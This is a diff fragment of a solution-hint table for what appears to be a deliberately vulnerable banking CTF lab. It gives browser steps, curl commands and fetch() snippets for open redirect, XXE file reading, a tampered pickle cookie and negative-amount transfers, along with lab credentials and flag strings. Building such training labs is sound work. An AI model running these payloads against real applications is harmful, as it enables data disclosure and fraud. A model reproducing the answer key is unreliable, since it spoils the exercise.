-        "walkthrough": "Submit valid credentials to `POST /login?next=https://evil.example.com` without following redirects. The 302 response sets `Location: https://evil.example.com` and `X-Redirect-Audit: FLAG{r0ck_open_redirect_next_param_44c}`.",
+        "browser_steps": (
+            "1. Open {BANK}/login?next=https://evil.example.com in your browser.\n"
+            "2. Before submitting, press F12 -> Network tab and tick **Preserve log**.\n"
+            "3. Sign in as arjun.mehta / Password@123. Your browser redirects off-site to `https://evil.example.com`.\n"
+            "4. In DevTools Network list, click the 302 `login?next=...` entry -> **Response Headers** -> read `X-Redirect-Audit: FLAG{...}` (or run the 1-line `curl -i` command below)."
+        ),
+        "console_script": "// Browsers hide headers on cross-origin 302 redirects from fetch(). Use DevTools Network -> tick 'Preserve log' -> log in at {BANK_PATH}/login?next=https://evil.example.com -> check 302 Response Header 'X-Redirect-Audit' (or run the curl command below).",
+        "command": "curl -i -X POST \"{BANK}/login?next=https://evil.example.com\" -d \"username=arjun.mehta&password=Password@123\"",
+        "walkthrough": "`/login` passes the `?next=` parameter directly to `redirect(dest)` without verifying same-host ownership, issuing a `302` off-site redirect carrying header `X-Redirect-Audit: FLAG{r0ck_open_redirect_next_param_44c}`.",
         "flag": FLAGS["open_redirect"],
     },
     "xxe": {
-        "browser_steps": "1. Log in and open Statements (`/statements`), scroll to the XML Statement Import form.\n2. Paste `<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///secrets_store/xxe_only.txt\">]><foo>&xxe;</foo>` and click Import.\n3. Read the resolved entity output showing the flag.",
-        "command": "curl -s -b u.txt -X POST http://127.0.0.1:5000/statements/import \\\n  --data-urlencode \"xml=<!DOCTYPE foo [<!ENTITY xxe SYSTEM 'file:///secrets_store/xxe_only.txt'>]><foo>&xxe;</foo>\"",
-        "walkthrough": "Submit `POST /statements/import` with `xml=<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file://<bank_dir>/secrets_store/xxe_only.txt\">]><foo>&xxe;</foo>` (or relative `secrets_store/xxe_only.txt`). `lxml` resolves the file and outputs `FLAG{r0ck_xxe_statement_import_7aa}`.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 and open Statements ({BANK}/statements).\n"
+            "2. Scroll to **Import XML Statement** and paste this exact XML payload:\n"
+            "   <!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///secrets_store/xxe_only.txt\">]><foo>&xxe;</foo>\n"
+            "3. Click Import XML Statement. The resolved file content prints FLAG{...} on screen!"
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/statements/import\",{method:\"POST\",headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"},body:\"xml=\"+encodeURIComponent('<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///secrets_store/xxe_only.txt\">]><foo>&xxe;</foo>')}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/statements/import\" --data-urlencode \"xml=<!DOCTYPE foo [<!ENTITY xxe SYSTEM 'file:///secrets_store/xxe_only.txt'>]><foo>&xxe;</foo>\"",
+        "walkthrough": "`/statements/import` parses XML with `lxml.etree.XMLParser(resolve_entities=True)`, allowing DOCTYPE external entities to read `secrets_store/xxe_only.txt` and output FLAG{r0ck_xxe_statement_import_7aa}.",
         "flag": FLAGS["xxe"],
     },
     "insecure_deserialization": {
-        "browser_steps": "1. Log in and visit Notifications (`/notifications`), click Save Preferences so cookie `notif_prefs` is created.\n2. Generate a harmless non-dict Base64 pickle cookie (e.g. `base64(pickle.dumps('pwned'))`) and paste it into `notif_prefs` inside Chrome DevTools (`F12` -> Application -> Cookies).\n3. Refresh `/notifications` to trigger deserialization detection and reveal the flag.",
-        "command": "python -c \"import pickle, base64, requests; p=base64.b64encode(pickle.dumps('pwned')).decode(); print(requests.get('http://127.0.0.1:5000/notifications', cookies={'notif_prefs':p}).text)\"",
-        "walkthrough": "Craft a safe Python pickle payload whose `__reduce__` returns a non-dict object (or non-dict pickled string/tuple), Base64-encode it into cookie `notif_prefs`, and request `GET /notifications`. The page unpickles it and displays `FLAG{r0ck_pickle_notif_prefs_rce_2d9}`.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 and visit Notifications ({BANK}/notifications).\n"
+            "2. Press F12 -> Console and paste the 1-line snippet below (it sets cookie `notif_prefs` to Base64 of `pickle.dumps('pwned')`: `gAWVCQAAAAAAAACMBXB3bmVklC4=` and reloads).\n"
+            "3. On reload, the server unpickles the tampered cookie instead of a settings dict and displays FLAG{...} right on the page!"
+        ),
+        "console_script": "document.cookie=\"notif_prefs=gAWVCQAAAAAAAACMBXB3bmVklC4=; path={BANK_PATH or '/'}\"; location.reload();",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -b \"notif_prefs=gAWVCQAAAAAAAACMBXB3bmVklC4=\" \"{BANK}/notifications\"",
+        "walkthrough": "`/notifications` deserializes cookie `notif_prefs` with Python `pickle` without signature checks or JSON schema enforcement. Sending a tampered pickle payload (`gAWVCQAAAAAAAACMBXB3bmVklC4=`) triggers detection and prints FLAG{r0ck_pickle_notif_prefs_rce_2d9}.",
         "flag": FLAGS["insecure_deserialization"],
     },
     "business_logic_info_exposure": {
-        "browser_steps": "1. Log in as `arjun.mehta` and open Send Money (`/transfers`).\n2. Enter recipient `XXXX-XXXX-7788` and amount `-50` (a negative number), then click Transfer.\n3. Your balance increases instead of decreasing and the page displays the flag (also check `/legacy/users-export`).",
-        "command": "curl -s -b u.txt -X POST http://127.0.0.1:5000/transfers \\\n  -d \"to_account_number=XXXX-XXXX-7788&amount=-50\"",
-        "walkthrough": "Either submit `POST /transfers` with `to_account_number=XXXX-XXXX-7788` and `amount=-50` (crediting sender and debiting recipient), or visit `GET /legacy/users-export`. Both return `FLAG{r0ck_negative_transfer_and_backup_leak_5f0}`.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 and open Send Money ({BANK}/transfers).\n"
+            "2. Enter destination account: XXXX-XXXX-7788\n"
+            "3. Enter a negative transfer amount: -50   and click Send Transfer.\n"
+            "4. Your balance increases instead of decreasing, and the confirmation banner prints FLAG{...}! (Also exposed at {BANK}/legacy/users-export.)"
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/transfers\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"to_account_number=XXXX-XXXX-7788&amount=-50\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/transfers\" -d \"to_account_number=XXXX-XXXX-7788&amount=-50\"",
+        "walkthrough": "`POST /transfers` checks `amount > balance` but never enforces `amount > 0`. Subtracting `-50` from your account credits your own balance while debiting Neha Kapoor, displaying FLAG{r0ck_negative_transfer_and_backup_leak_5f0}.",
         "flag": FLAGS["business_logic_info_exposure"],
     },
 }
